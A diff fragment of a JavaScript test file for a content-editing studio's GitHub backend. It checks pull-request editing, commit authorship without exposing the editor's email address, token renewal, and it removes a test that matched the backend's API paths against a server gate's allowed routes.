+  gh.commitFiles('studio/by-a-colleague', { 'docs-content/README.md': '# Welcome, colleagues\n' }, 'Their edit');
+  const theirs = await (await fetch(`${gh.apiBase}${R}/pulls`, { method: 'POST', headers: { authorization: `Bearer ${gh.token}`, 'content-type': 'application/json' }, body: JSON.stringify({ title: 'Theirs', body: 'Plain.', head: 'studio/by-a-colleague', base: 'main' }) })).json();
+  const touched = await backend.updateChangeRequest(String(theirs.number), { description: 'Plain, but edited by her.' });
+  assert.equal(touched.author.login, 'neoflix-studio[bot]');
+  assert.equal(gh.pulls.get(theirs.number).body, 'Plain, but edited by her.');
 
   // publishing
   await backend.mergeChangeRequest(cr.id, { message: 'New welcome' });
@@ -379,31 +570,19 @@ test('her work carries her name and never her address', async (t) => {
   assert.equal(onMain.author.name, 'Dr. Editor');
   assert.match(onMain.message, /^New welcome\n\nStudio-Editor: Dr\. Editor$/);
   assert.equal((await backend.readFile('main', 'docs-content/README.md')).content, '# Welcome!\n');
+  assert.equal((await backend.readFile('main', 'netlify.toml')).content, '[build]\n');
 
   // her address appears nowhere GitHub stores
   const everything = JSON.stringify([...gh.objects.values(), ...gh.pulls.values(), ...gh.issues.values(), ...gh.comments.values()]);
   assert.ok(!everything.includes(HER), 'no Google address in the repository, pull requests or issues');
+  assert.ok(!everything.includes(user.login), 'nor her id');
   assert.ok(everything.includes('noreply@neoflix.care'));
 
   // the session renews itself on the way, and the new one is used from then on
   assert.equal(stored.length, 0);
-  clock += 2 * 86400 * 1000;
+  clock += 2 * DAYS;
   await backend.head('main');
   assert.equal(stored.length, 1);
   await backend.head('main');
   assert.equal(sent.at(-1), `Bearer ${stored[0]}`);
-});
-
-test('every GitHub call github.js makes is one the gate lets through', async () => {
-  const { ROUTES } = await import('../server/gate.js');
-  const src = readFileSync(new URL('../core/backends/github.js', import.meta.url), 'utf8');
-  const calls = [...src.matchAll(/#repoPath\((['`])(.*?)\1\)/g)].map((m) => m[2]);
-  assert.ok(calls.length > 20, `found ${calls.length} calls`);
-  // Fill each ${…} with a value of the right shape.
-  const sample = (expr) => (/sha/i.test(expr) ? 'a'.repeat(40) : /number|\bn\b|id\)/i.test(expr) ? '12' : 'studio/x');
-  for (const call of calls) {
-    const path = call.replace(/\$\{([^}]+)\}/g, (_, e) => sample(e));
-    assert.ok(ROUTES.some(([, re]) => re.test(path)), `the gate has no route for ${call} (as ${path}); add one to ROUTES in server/gate.js`);
-  }
-  assert.ok(src.includes("this.#get('/user')"), 'init still asks /user, which the gate answers itself');
 });
